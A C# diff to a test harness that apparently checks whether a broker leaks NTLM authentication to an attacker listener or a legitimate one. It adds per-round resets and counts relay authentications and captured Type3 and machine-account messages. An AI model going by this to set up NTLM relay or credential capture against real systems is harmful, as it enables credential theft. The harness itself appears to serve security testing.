@@ -388,6 +388,7 @@ public sealed class ClientRunner
         Write($"LISTENERS ntlm attacker={_cfg.AttackerListenIp}:{_cfg.NtlmLdapPort} legit={_cfg.LegitListenIp}:{_cfg.NtlmLdapPort}");
         for (int i = 1; i <= rounds; i++)
         {
+            attacker.BeginRound(); legit.BeginRound();
             int a0 = attacker.Connections, l0 = legit.Connections, lc0 = legit.Type3Count;
             var safe = CallBroker(_cfg.AllowedHost);
             bool legitHit = legit.WaitForConnection(l0, 10000);
@@ -398,6 +399,7 @@ public sealed class ClientRunner
             Add("SAFE_NTLM_ATTACKER_NO_HIT", attacker.Connections == a0);
             Write($"ROUND {tag}/{i} SAFE guardPassed={safe.GuardPassed} stage={safe.Stage} legitHit={legitHit} legitType3={legitType3} attackerHits={attacker.Connections - a0}");
 
+            attacker.BeginRound(); legit.BeginRound();
             int a1 = attacker.Connections, l1 = legit.Connections, ra0 = attacker.RelayAuthCount, rr0 = attacker.RelayReadCount, t30 = attacker.Type3Count, svc30 = attacker.SvcType3Count;
             var atk = CallBroker(_cfg.AttackHostNtlm);
             bool atkHit = attacker.WaitForConnection(a1, 10000);
@@ -441,12 +443,14 @@ public sealed class ClientRunner
         Thread.Sleep(250);
         for (int i = 1; i <= rounds; i++)
         {
+            attacker.BeginRound(); legit.BeginRound();
             int a0 = attacker.Connections, l0 = legit.Connections;
             var safe = CallBroker(_cfg.AllowedHost);
             bool legitHit = legit.WaitForConnection(l0, 10000);
             Thread.Sleep(100);
             Add("MACHINE_SAFE_REACHED_LEGIT", legitHit);
             Add("MACHINE_SAFE_ATTACKER_NO_HIT", attacker.Connections == a0);
+            attacker.BeginRound(); legit.BeginRound();
             int a1 = attacker.Connections, l1 = legit.Connections, t30 = attacker.Type3Count, m30 = attacker.MachineType3Count;
             var atk = CallBroker(_cfg.AttackHostMachine);
             bool atkHit = attacker.WaitForConnection(a1, 10000);
